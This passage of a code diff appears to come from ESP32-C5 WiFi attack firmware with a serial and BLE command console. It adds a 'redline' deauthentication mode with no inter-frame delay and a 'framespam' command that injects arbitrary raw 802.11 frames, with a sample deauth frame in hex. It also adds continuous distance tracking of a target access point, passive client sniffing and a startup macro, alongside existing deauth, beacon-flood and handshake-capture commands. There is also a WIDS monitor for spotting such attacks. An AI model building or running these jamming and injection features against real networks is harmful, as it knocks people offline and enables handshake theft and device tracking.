+        if (n5 < 0) n5 = 0;
+        for (int i = 0; i < n5 && total < 64; i++) {
+            uint8_t *b = WiFi.BSSID(i);
+            if (!b) continue;
+            strncpy(aps[total].ssid, WiFi.SSID(i).c_str(), 32); aps[total].ssid[32]=0;
+            memcpy(aps[total].bssid, b, 6);
+            aps[total].rssi = WiFi.RSSI(i);
+            aps[total].ch   = WiFi.channel(i);
+            aps[total].enc  = (uint8_t)WiFi.encryptionType(i);
+            total++;
+        }
+        WiFi.scanDelete();
+        esp_wifi_set_band(WIFI_BAND_2G);  // restore default
+
+        if (total == 0) { out->println("None"); return; }
+
+        for (int i = 0; i < total; i++) {
+            uint8_t *b = aps[i].bssid;
+            const char *enc;
+            switch ((wifi_auth_mode_t)aps[i].enc) {
                 case WIFI_AUTH_OPEN:          enc="OPEN"; break;
                 case WIFI_AUTH_WEP:           enc="WEP"; break;
                 case WIFI_AUTH_WPA_PSK:       enc="WPA1"; break;
                 case WIFI_AUTH_WPA2_PSK:      enc="WPA2"; break;
                 case WIFI_AUTH_WPA_WPA2_PSK:  enc="WPA1/2"; break;
-                case WIFI_AUTH_WPA3_PSK:      enc="WPA3[PMF]"; break;
-                case WIFI_AUTH_WPA2_WPA3_PSK: enc="WPA2/3[PMF?]"; break;
-                case WIFI_AUTH_WAPI_PSK:      enc="WAPI"; break;
-                default:                      enc="ENC("+String((int)WiFi.encryptionType(i))+")"; break;
+                case WIFI_AUTH_WPA3_PSK:      enc="WPA3"; break;
+                case WIFI_AUTH_WPA2_WPA3_PSK: enc="WPA2/3"; break;
+                default:                      enc="ENC"; break;
             }
             char buf[160];
-            snprintf(buf, sizeof(buf), "[%2d] %-28s %02X:%02X:%02X:%02X:%02X:%02X RSSI:%4d Ch:%3d %s %s",
-                i+1, WiFi.SSID(i).c_str(),
+            snprintf(buf, sizeof(buf), "[%2d] %-28s %02X:%02X:%02X:%02X:%02X:%02X RSSI: %4d Ch: %3d %s %s",
+                i+1, aps[i].ssid,
                 b[0],b[1],b[2],b[3],b[4],b[5],
-                WiFi.RSSI(i), WiFi.channel(i),
-                WiFi.channel(i)>14?"5GHz":"2.4G", enc.c_str());
+                aps[i].rssi, aps[i].ch,
+                aps[i].ch > 14 ? "5GHz" : "2.4G", enc);
             out->println(buf);
         }
-        WiFi.scanDelete();
     }
     else if (line.startsWith("connect ")) {
         String r=line.substring(8); int sp=r.indexOf(' ');
@@ -3851,15 +4750,21 @@ static void handleSerialCmd(const String &line) {
     else if (line=="deauth")       { out->println("Usage: deauth <bssid> [channel]  OR  deauth <bssid> <client> <channel>"); }
     else if (line=="deauthstop")   { handleDeauthStop(); out->println("Done"); }
     else if (line.startsWith("deauthperf ") || line == "deauthperf") {
-        // deauthperf [eco|normal|turbo]
+        // deauthperf [eco|normal|redline]
         String arg = line.length() > 11 ? line.substring(11) : "";
         arg.trim();
-        if (arg == "eco")         { s_deauthPerfMode = DEAUTH_ECO;    out->println("[deauthperf] eco — low fps, cool"); }
-        else if (arg == "turbo")  { s_deauthPerfMode = DEAUTH_TURBO;  out->println("[deauthperf] turbo — max fps, hot"); }
-        else if (arg == "normal") { s_deauthPerfMode = DEAUTH_NORMAL; out->println("[deauthperf] normal — balanced"); }
+        if (arg == "eco")           { s_deauthPerfMode = DEAUTH_ECO;     out->println("[deauthperf] eco — low fps, cool"); }
+        else if (arg == "normal")   { s_deauthPerfMode = DEAUTH_NORMAL;  out->println("[deauthperf] normal — balanced"); }
+        else if (arg == "redline")  {
+            s_deauthPerfMode = DEAUTH_REDLINE;
+            out->println("[deauthperf] *** REDLINE MODE ***");
+            out->println("  Maximum TX rate — no inter-frame delay.");
+            out->println("  WARNING: chip runs very hot. Thermal throttle kicks in at 80C.");
+            out->println("  Sustained use without airflow may permanently damage the chip.");
+        }
         else {
-            const char *names[] = {"eco", "normal", "turbo"};
-            char buf[64]; snprintf(buf, sizeof(buf), "[deauthperf] current=%s  usage: deauthperf [eco|normal|turbo]",
+            const char *names[] = {"eco", "normal", "redline"};
+            char buf[72]; snprintf(buf, sizeof(buf), "[deauthperf] current=%s  usage: deauthperf [eco|normal|redline]",
                 names[s_deauthPerfMode]);
             out->println(buf);
         }
@@ -3900,6 +4805,68 @@ static void handleSerialCmd(const String &line) {
         out->println(buf);
     }
     else if (line=="beaconstop")   { handleBeaconFloodStop(); out->println("Done"); }
+    else if (line.startsWith("framespam ") || line == "framespam") {
+        // framespam <hex> [rate_ms=0] [count=0]
+        // hex = raw 802.11 frame bytes, e.g. "80000000ffffffff..."
+        // rate_ms=0 means as fast as possible
+        // count=0 means infinite until framespamstop
+        //
+        // Example — custom probe request:
+        //   framespam 40000000ffffffffffff020000000000000000000000
+        //
+        // Example — custom deauth:
+        //   framespam c0003a01ffffffffffff02aabbcc00001234567890ab00000700
+        String r = line.length() > 10 ? line.substring(10) : "";
+        r.trim();
+        if (r.length() == 0) {
+            out->println("Usage: framespam <hex_frame> [rate_ms=0] [count=0]");
+            out->println("       framespamstop");
+            out->println("Example: framespam 80000000ffffffffffff02aabbccddee00 0 100");
+        } else {
+            // Parse: hex [rate_ms] [count]
+            int sp1 = r.indexOf(' ');
+            String hexStr  = sp1 < 0 ? r : r.substring(0, sp1);
+            String rest    = sp1 < 0 ? "" : r.substring(sp1 + 1);
+            int sp2 = rest.indexOf(' ');
+            uint32_t rateMs = sp2 < 0 ? rest.toInt() : rest.substring(0, sp2).toInt();
+            uint32_t count  = sp2 < 0 ? 0 : rest.substring(sp2 + 1).toInt();
+
+            // Decode hex string to bytes
+            int hexLen = hexStr.length();
+            if (hexLen < 2 || hexLen > 500 || (hexLen & 1)) {
+                out->println("Error: hex must be 2-500 chars, even length");
+            } else {
+                uint8_t frameBuf[250];
+                int frameLen = hexLen / 2;
+                for (int i = 0; i < frameLen; i++) {
+                    char h[3] = { hexStr[i*2], hexStr[i*2+1], 0 };
+                    frameBuf[i] = (uint8_t)strtoul(h, nullptr, 16);
+                }
+
+                // Stop previous if running
+                if (s_fsTask) { s_fsStop = true; unsigned long t=millis(); while(s_fsTask&&millis()-t<1000)delay(10); }
+
+                // Copy frame to global buffer
+                memcpy(s_fsFrame, frameBuf, frameLen);
+                s_fsFrameLen = frameLen;
+                s_fsRateMs   = rateMs;
+                s_fsCount    = count;
+                s_fsStop     = false;
+
+                if (!taskCreate(fsTaskFn, "framespam", 3072, nullptr, 4, &s_fsTask)) return;
+                taskRegAdd("framespam", &s_fsTask, &s_fsStop, RES_TX_INJECT);
+                char buf[64];
+                snprintf(buf, sizeof(buf), "Spamming %d-byte frame @ %lums rate, count=%lu",
+                    frameLen, (unsigned long)rateMs, (unsigned long)count);
+                out->println(buf);
+            }
+        }
+    }
+    else if (line=="framespamstop") {
+        s_fsStop = true;
+        unsigned long t = millis(); while(s_fsTask && millis()-t < 1000) delay(10);
+        out->println("Done.");
+    }
     else if (line.startsWith("handshake ")) {
         // handshake <bssid> <channel> [seconds=30]
         // handshake <bssid> all [seconds=60]   ← hop all channels
@@ -4109,72 +5076,151 @@ static void handleSerialCmd(const String &line) {
         else        out->println("Done.");
     }
     else if (line.startsWith("radar ")) {
-        // radar <bssid> [seconds=10]
-        // Continuously scan and estimate distance to target AP
+        // radar <bssid> — continuous distance estimation every 5s, radarstop to cancel
         String r = line.substring(6);
         int sp = r.indexOf(' ');
         String macStr = sp < 0 ? r : r.substring(0, sp);
-        uint16_t durSec = sp < 0 ? 10 : (uint16_t)r.substring(sp+1).toInt();
-        if (durSec < 3) durSec = 3;
-        if (durSec > 60) durSec = 60;
 
         uint8_t tgt[6] = {0};
-        { int idx=0;
-          for(int i=0;i<6&&idx<(int)macStr.length();i++){
-              tgt[i]=(uint8_t)strtoul(macStr.substring(idx,idx+2).c_str(),nullptr,16);
-              idx+=2; if(idx<(int)macStr.length()&&macStr[idx]==':') idx++;
+        { int idx = 0;
+          for (int i = 0; i < 6 && idx < (int)macStr.length(); i++) {
+              tgt[i] = (uint8_t)strtoul(macStr.substring(idx, idx+2).c_str(), nullptr, 16);
+              idx += 2; if (idx < (int)macStr.length() && macStr[idx] == ':') idx++;
           }
         }
 
+        // Stop any running radar first
+        if (s_radarTask) { s_radarStop = true; unsigned long t=millis(); while(s_radarTask&&millis()-t<1000) delay(10); }
+        memcpy(s_radarBssid, tgt, 6);
+        s_radarStop = false;
+        xTaskCreate(radarTaskFn, "radar", 4096, nullptr, 3, &s_radarTask);
+        taskRegAdd("radar", &s_radarTask, &s_radarStop, RES_WIFI_SCAN);
         char hdr[48];
-        snprintf(hdr,sizeof(hdr),"Radar: %02X:%02X:%02X:%02X:%02X:%02X %ds",
-            tgt[0],tgt[1],tgt[2],tgt[3],tgt[4],tgt[5], durSec);
+        snprintf(hdr, sizeof(hdr), "Radar: %02X:%02X:%02X:%02X:%02X:%02X (continuous)",
+            tgt[0],tgt[1],tgt[2],tgt[3],tgt[4],tgt[5]);
         out->println(hdr);
-        out->println("Distance  RSSI  Bars");
-
-        // TX power reference at 1m (dBm) — typical AP
-        const float TX_POWER_1M = -45.0f;
-        const float PATH_LOSS_N  = 2.5f;  // indoor/mixed
-
-        unsigned long end = millis() + (unsigned long)durSec * 1000UL;
-        while (millis() < end) {
-            int n = WiFi.scanNetworks(false, false, false, 150);
-            for (int i = 0; i < n; i++) {
-                uint8_t *b = WiFi.BSSID(i);
-                if (!b) continue;
-                if (memcmp(b, tgt, 6) == 0) {
-                    int rssi = WiFi.RSSI(i);
-                    // Distance estimate using log-distance model
-                    float ratio = (TX_POWER_1M - (float)rssi) / (10.0f * PATH_LOSS_N);
-                    float dist  = powf(10.0f, ratio);
-
-                    // Signal bars (1-5)
-                    int bars = 1;
-                    if (rssi > -50) bars = 5;
-                    else if (rssi > -60) bars = 4;
-                    else if (rssi > -70) bars = 3;
-                    else if (rssi > -80) bars = 2;
-
-                    char barStr[6] = "-----";
-                    for (int j = 0; j < bars; j++) barStr[j] = '#';
-
-                    char row[48];
-                    if (dist >= 100.0f)
-                        snprintf(row,sizeof(row),"~>100m    %4d  %s", rssi, barStr);
-                    else if (dist >= 10.0f)
-                        snprintf(row,sizeof(row),"~%5.1fm   %4d  %s", dist, rssi, barStr);
-                    else
-                        snprintf(row,sizeof(row),"~%4.1fm    %4d  %s", dist, rssi, barStr);
-                    out->println(row);
-                    break;
-                }
-            }
-            WiFi.scanDelete();
-            delay(500);
+    }
+    else if (line=="radarstop") {
+        s_radarStop = true;
+        unsigned long t = millis();
+        while (s_radarTask && millis()-t < 1000) delay(10);
+        out->println("Radar stopped.");
+    }
+    else if (line=="wids") {
+        if (s_widsTask) { out->println("WIDS already running. widsstop first."); }
+        else {            memset(s_widsTrack, 0, sizeof(s_widsTrack));
+            s_widsStop = false;
+            if (!taskCreate(widsTaskFn, "wids", 6144, nullptr, 3, &s_widsTask)) return;
+    taskRegAdd("wids", &s_widsTask, &s_widsStop, RES_PROMISCUOUS);
+            out->println("WIDS started — monitoring for deauth flood, evil twin, beacon flood, probe flood, EAPOL injection.");
         }
+    }
+    else if (line=="widsstop") {
+        s_widsStop = true;
+        unsigned long t = millis();
+        while (s_widsTask && millis()-t < 2000) delay(10);
+        out->println("WIDS stopped.");
+    }
+    else if (line.startsWith("clientscan") || line == "clientscan") {
+        // clientscan [sec=15]  — passive sniff all channels for client devices
+        int sec = 15;
+        if (line.length() > 11) sec = line.substring(11).toInt();
+        if (sec < 5) sec = 5; if (sec > 120) sec = 120;
+        if (s_cscanTask) {
+            s_cscanStop = true;
+            unsigned long t=millis(); while(s_cscanTask&&millis()-t<1000)delay(10);
+        }
+        s_cscanStop = false;
+        uint32_t durMs = (uint32_t)sec * 1000;
+        if (!taskCreate(cscanTaskFn, "cscan", 4096, (void*)(uintptr_t)durMs, 3, &s_cscanTask)) return;
+        taskRegAdd("cscan", &s_cscanTask, &s_cscanStop, RES_PROMISCUOUS);
+        char buf[48]; snprintf(buf, sizeof(buf), "Client scan started (%ds)...", sec);
+        out->println(buf);
+    }
+    else if (line=="clientscanstop") {
+        s_cscanStop = true;
+        unsigned long t = millis(); while(s_cscanTask&&millis()-t<1000)delay(10);
         out->println("Done.");
     }
+    else if (line=="tasks") {
+        out->println("Active tasks:");
+        taskRegStatus(out);
+    }
+    else if (line=="stopall") {
+        stopAll(out);
+    }
+    else if (line.startsWith("macro ") || line == "macro") {
+        // macro set <cmds>  — save startup macro (use \n to separate commands)
+        // macro clear       — delete startup macro
+        // macro show        — print current macro
+        // macro run         — run current macro now
+        String arg = line.length() > 6 ? line.substring(6) : "";
+        arg.trim();
+        if (arg.startsWith("set ")) {
+            String cmds = arg.substring(4);
+            // Replace literal \n with actual newlines
+            cmds.replace("\\n", "\n");
+            if (cmds.length() > MACRO_MAX_LEN) {
+                out->println("Error: macro too long (max 512 chars)");
+            } else {
+                macroSave(cmds.c_str());
+                char buf[48]; snprintf(buf, sizeof(buf), "Macro saved (%d chars).", cmds.length());
+                out->println(buf);
+            }
+        } else if (arg == "clear") {
+            macroClear();
+            out->println("Macro cleared.");
+        } else if (arg == "show") {
+            String m = macroGet();
+            if (m.length() == 0) out->println("(no macro set)");
+            else { out->println("--- startup macro ---"); out->println(m); out->println("---"); }
+        } else if (arg == "run") {
+            String m = macroGet();
+            if (m.length() == 0) out->println("(no macro set)");
+            else macroRun(m.c_str());
+        } else {
+            out->println("Usage:");
+            out->println("  macro set <cmd1>\\n<cmd2>  — save (\\n = newline)");
+            out->println("  macro show                 — print current macro");
+            out->println("  macro run                  — run now");
+            out->println("  macro clear                — delete");
+        }
+    }
     else if (line=="ping")         { out->println("PONG"); }
+    else if (line=="selftest") {
+        // Smoke tests — verify core subsystems without radio
+        int pass = 0, fail = 0;
+        auto ok  = [&](const char *n){ LOG_printf(C_GREEN "  PASS %s\n" C_RESET, n); pass++; };
+        auto err = [&](const char *n, const char *why){ LOG_printf(C_RED "  FAIL %s: %s\n" C_RESET, n, why); fail++; };
+
+        LOG_printf(C_CYAN "[selftest] running...\n" C_RESET);
+
+        // 1. CRC8
+        { uint8_t d[] = {0x01, 0x02, 0x03};
+          uint8_t c = c5_crc8(d, 3);
+          c == c5_crc8(d, 3) ? ok("CRC8 deterministic") : err("CRC8", "not deterministic"); }
+
+        // 2. Frame build/parse roundtrip
+        { uint8_t pay[] = {0xAB, 0xCD};
+          uint8_t f[16]; uint16_t n = c5_build_frame(f, 0x42, pay, 2);
+          if (n >= 5 && f[0] == 0xAA && f[1] == 0x42 && f[2] == 2 && f[3] == 0xAB && f[4] == 0xCD)
+              ok("frame build");
+          else err("frame build", "bad output"); }
+
+        // 3. Heap available
+        { size_t free = heap_caps_get_free_size(MALLOC_CAP_DEFAULT);
+          free > 50000 ? ok("heap >50KB") : err("heap", "low memory"); }
+
+        // 4. WiFi driver alive
+        { wifi_mode_t m; esp_wifi_get_mode(&m) == ESP_OK ? ok("WiFi driver") : err("WiFi driver", "esp_wifi_get_mode failed"); }
+
+        // 5. BLE terminal connected
+        { bleTerminalConnected() ? ok("BLE connected") : ok("BLE not connected (OK if USB)"); }
+
+        LOG_printf(C_CYAN "[selftest] %d pass, %d fail\n" C_RESET, pass, fail);
+        if (fail == 0) out->println("SELFTEST OK");
+        else           out->println("SELFTEST FAIL");
+    }
     else if (line=="reset")        { out->println("Restarting..."); delay(100); ESP.restart(); }
     else if (line.startsWith("txpower ")) {
         int8_t pwr = (int8_t)line.substring(8).toInt();
@@ -4213,6 +5259,8 @@ void setup() {
     WiFi.mode(WIFI_STA);
     WiFi.disconnect(true);
 
+    c5_temp_init();  // init temperature sensor once at boot
+
     bleTerminalBegin("C5-WiFi6");
     bleTerminalSetCommandHandler(handleSerialCmd);
 
@@ -4244,6 +5292,7 @@ void setup() {
     });
 
     Serial.println("\nC5 WiFi6 coprocessor ready. Type 'help'");
+    macroLoad();  // run startup macro if set
 }
 
 void loop() {
